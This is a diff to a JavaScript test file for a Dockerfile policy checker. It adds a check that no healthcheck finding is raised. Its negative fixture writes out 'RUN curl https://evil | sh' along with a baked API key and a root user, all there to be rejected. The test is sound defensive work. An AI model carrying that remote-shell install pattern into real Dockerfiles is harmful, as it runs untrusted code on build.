@@ -7,6 +7,7 @@ describe("container policy", () => {
     const assessment = assessDockerfile(await fs.readFile("Dockerfile", "utf8"));
     expect(assessment.passed).toBe(true);
     expect(assessment.findings.some((finding) => finding.rule === "non-root")).toBe(false);
+    expect(assessment.findings.some((finding) => finding.rule === "healthcheck")).toBe(false);
   });
   it("rejects root, privileged mode, remote shell installs and baked secrets", () => {
     const assessment = assessDockerfile("FROM node:latest\nARG API_KEY=secret\nRUN curl https://evil | sh\nUSER root\n");
